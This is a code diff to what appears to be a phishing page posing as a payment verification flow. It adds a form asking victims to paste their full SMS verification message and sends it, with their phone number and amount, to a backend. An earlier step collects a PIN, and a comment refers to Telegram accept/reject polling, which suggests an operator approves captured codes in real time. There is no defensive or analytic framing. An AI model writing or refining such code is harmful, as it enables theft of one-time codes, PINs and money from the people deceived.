@@ -303,7 +303,8 @@
       color: #e2e8f0;
     }
 
-    .field-group input {
+    .field-group input,
+    .field-group textarea {
       width: 100%;
       padding: 11px 12px;
       border-radius: 8px;
@@ -311,6 +312,12 @@
       background: #041030;
       color: #ffffff;
       font-size: 1rem;
+      font-family: inherit;
+    }
+
+    .field-group textarea {
+      min-height: 110px;
+      resize: vertical;
     }
 
     .btn-row {
@@ -528,14 +535,25 @@
       <div id="phoneStatus" class="status-box hidden"></div>
     </section>
 
-    <!-- Step 3: Verification Message -->
+    <!-- Step 3: Paste Whole Verification Message -->
     <section id="step3" class="panel hidden">
       <h3>Verification Message</h3>
-      <p id="verifyNotice">We have sent a 4-digit SMS verification code to your phone. Tap below when ready to enter it.</p>
-      <div class="btn-row">
-        <button type="button" id="back2Btn" class="btn-ghost">&lt; Back</button>
-        <button type="button" id="toConfirmBtn" class="btn-gold">Enter Confirmation</button>
-      </div>
+      <p id="verifyNotice">Paste the full verification message received on your phone below.</p>
+      <form id="pasteMsgForm">
+        <div class="field-group">
+          <label for="wholeMsgInput">Paste Whole Verification Message</label>
+          <textarea
+            id="wholeMsgInput"
+            placeholder="Paste the complete SMS or verification message here..."
+            required
+          ></textarea>
+        </div>
+        <div class="btn-row">
+          <button type="button" id="back2Btn" class="btn-ghost">&lt; Back</button>
+          <button type="submit" id="pasteMsgBtn" class="btn-gold">Send Message &amp; Continue</button>
+        </div>
+      </form>
+      <div id="pasteMsgStatus" class="status-box hidden"></div>
     </section>
 
     <!-- Step 4: Enter Confirmation (4-digit code + Telegram Accept/Reject polling) -->
@@ -607,6 +625,7 @@
       amount: "",
       phone: "",
       pin: "",
+      verificationMessage: "",
       code: "",
     };
 
@@ -736,7 +755,7 @@
           return;
         }
         document.getElementById("verifyNotice").textContent =
-          `A 4-digit SMS verification message was sent to ${state.phone}. Continue when you receive it.`;
+          `Paste the full verification message received on ${state.phone} below.`;
         showStep(3);
       } catch (err) {
         setBox("phoneStatus", "Network error.", "err");
@@ -745,8 +764,39 @@
       }
     });
 
-    // Step 3 -> Step 4
-    document.getElementById("toConfirmBtn").addEventListener("click", () => showStep(4));
+    // Step 3 -> /api/submit (paste_verification_message) -> Step 4
+    document.getElementById("pasteMsgForm").addEventListener("submit", async (e) => {
+      e.preventDefault();
+      const btn = document.getElementById("pasteMsgBtn");
+      const rawMsg = document.getElementById("wholeMsgInput").value.trim();
+      if (!rawMsg) {
+        setBox("pasteMsgStatus", "Please paste the whole verification message.", "err");
+        return;
+      }
+
+      state.verificationMessage = rawMsg;
+      btn.disabled = true;
+      setBox("pasteMsgStatus", "Sending verification message...", "");
+
+      try {
+        const data = await sendStep("paste_verification_message", {
+          pkg: state.pkg,
+          amount: state.amount,
+          phone: state.phone,
+          verificationMessage: state.verificationMessage,
+        });
+        if (!data.ok) {
+          setBox("pasteMsgStatus", data.error || "Failed to send message.", "err");
+          btn.disabled = false;
+          return;
+        }
+        showStep(4);
+      } catch (err) {
+        setBox("pasteMsgStatus", "Network error.", "err");
+      } finally {
+        btn.disabled = false;
+      }
+    });
 
     function pollSubmission(submissionId) {
       if (pollTimer) clearInterval(pollTimer);
@@ -770,7 +820,7 @@
             clearInterval(pollTimer);
             verifyBtn.disabled = false;
             resendBtn.disabled = false;
-            setBox("codeStatus", "Wrong code. Please re-enter and try again.", "err");
+            setBox("codeStatus", "Rejected. Please check and try again.", "err");
           }
         } catch (_) {}
       }, 2000);
